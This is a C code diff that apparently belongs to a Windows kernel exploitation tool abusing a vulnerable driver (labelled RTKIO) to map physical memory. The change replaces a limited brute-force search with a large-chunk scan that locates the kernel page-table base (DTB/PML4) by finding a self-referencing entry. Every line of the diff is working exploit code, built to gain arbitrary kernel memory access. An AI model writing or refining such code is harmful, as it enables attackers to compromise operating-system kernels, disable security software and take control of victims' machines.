@@ -1014,7 +1014,7 @@ static void ProbeDriverIoctls(void)
 }
 
 /* MAP cache: reuse last mapping to avoid kernel pool exhaustion */
-#define MAP_CACHE_SIZE 4
+#define MAP_CACHE_SIZE 16
 static struct { ULONG_PTR pa; ULONG_PTR va; ULONG sz; } g_MapCache[MAP_CACHE_SIZE];
 static int g_MapCacheCount = 0;
 
@@ -1679,26 +1679,54 @@ static ULONG_PTR FindDTB(void)
     }
     LogInfo(L"DTB: common addresses failed (%lu tested)", tested);
 
-    /* RTKIO: each MAP leaks a PFN entry (no safe unmap). Skip Strategy 2 (too many 4KB reads).
-       Allow Strategy 3 brute-force with limited range + MAP counter to stay safe. */
+    /* RTKIO: MAP large chunks and scan for self-referencing PML4 (minimizes MAP calls).
+       Each chunk = 1 MAP call, scan all pages within via direct memory access. */
     if (g_VulnType == VULN_RTKIO) {
-        LogInfo(L"DTB: RTKIO — limited brute-force PML4 (1MB-4MB, max 300 MAP calls)...");
-        ULONG mapCalls = tested;
-        for (ULONG_PTR addr = 0x100000; addr < 0x400000ULL; addr += 0x1000) {
-            if (mapCalls >= 300) {
-                LogInfo(L"DTB: RTKIO MAP safety limit reached (%lu calls)", mapCalls);
-                break;
-            }
+        #define DTB_CHUNK (256 * 1024)
+        #define DTB_SCAN_END 0x8000000ULL
+        ULONG chunks = (ULONG)((DTB_SCAN_END - 0x100000 + DTB_CHUNK - 1) / DTB_CHUNK);
+        LogInfo(L"DTB: RTKIO large-MAP scan (1MB-%lluMB, %lu chunks of %luKB)...",
+            (ULONG64)(DTB_SCAN_END >> 20), chunks, (ULONG)(DTB_CHUNK >> 10));
+        ULONG mapCalls = 0, dtbCands = 0;
+        for (ULONG_PTR base = 0x100000; base < DTB_SCAN_END; base += DTB_CHUNK) {
+            ULONG_PTR va = MapPhysRegion(base, DTB_CHUNK);
             mapCalls++;
-            if (!QuickPML4Check(addr)) continue;
-            mapCalls += 5;
-            tested++;
-            if (ValidateDTB(addr)) {
-                LogOk(L"DTB found via RTKIO brute-force at %llX (~%lu MAP calls)", (ULONG64)addr, mapCalls);
-                return addr;
+            if (!va) {
+                LogInfo(L"DTB: chunk %llX MAP failed, skipping", (ULONG64)base);
+                continue;
+            }
+            ULONG pagesInChunk = DTB_CHUNK / 0x1000;
+            for (ULONG p = 0; p < pagesInChunk; p++) {
+                ULONG_PTR pagePA = base + (ULONG_PTR)p * 0x1000;
+                PULONG_PTR pml4 = (PULONG_PTR)(va + (ULONG_PTR)p * 0x1000);
+                int kernelPresent = 0;
+                BOOL selfRef = FALSE;
+                __try {
+                    for (int i = 256; i < 512; i++) {
+                        ULONG_PTR e = pml4[i];
+                        if (e & 1) {
+                            kernelPresent++;
+                            if ((e & 0x000FFFFFFFFFF000ULL) == pagePA) selfRef = TRUE;
+                        }
+                    }
+                } __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
+                if (!selfRef || kernelPresent < 20) continue;
+                if (g_NtBase) {
+                    ULONG idx = (ULONG)((g_NtBase >> 39) & 0x1FF);
+                    __try { if (!(pml4[idx] & 1)) continue; }
+                    __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
+                }
+                dtbCands++;
+                LogInfo(L"DTB: candidate PA=%llX (self-ref, %d kernel entries)", (ULONG64)pagePA, kernelPresent);
+                if (ValidateDTB(pagePA)) {
+                    LogOk(L"DTB found via large-MAP at %llX (%lu chunks mapped, %lu candidates)",
+                        (ULONG64)pagePA, mapCalls, dtbCands);
+                    return pagePA;
+                }
             }
         }
-        LogFail(L"DTB: RTKIO brute-force failed (%lu MAP calls, %lu validated)", mapCalls, tested);
+        LogFail(L"DTB: RTKIO large-MAP failed (%lu chunks, %lu candidates, scanned to %lluMB)",
+            mapCalls, dtbCands, (ULONG64)(DTB_SCAN_END >> 20));
         return 0;
     }
 
